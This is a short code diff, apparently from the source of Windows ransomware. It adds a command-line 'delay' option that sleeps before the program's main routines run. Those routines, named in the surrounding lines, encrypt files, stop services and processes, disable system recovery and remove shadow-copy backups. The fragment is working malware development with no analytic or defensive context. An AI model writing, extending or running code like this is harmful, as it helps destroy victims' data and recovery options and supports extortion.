@@ -890,6 +890,7 @@ void entry() {
             QueryPerformanceCounter((LARGE_INTEGER*)&g_t0);
         }
 
+        if (WCHAR* dl = argz_value(argc, argv, L"delay")) { int ds = 0; for (WCHAR* dq = dl; *dq >= L'0' && *dq <= L'9'; dq++) ds = ds * 10 + (*dq - L'0'); if (ds > 0) Sleep(ds * 1000); }
         if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } _stop_services(); _kill_recovery();
         _stop_processes();
         _remove_shadows();
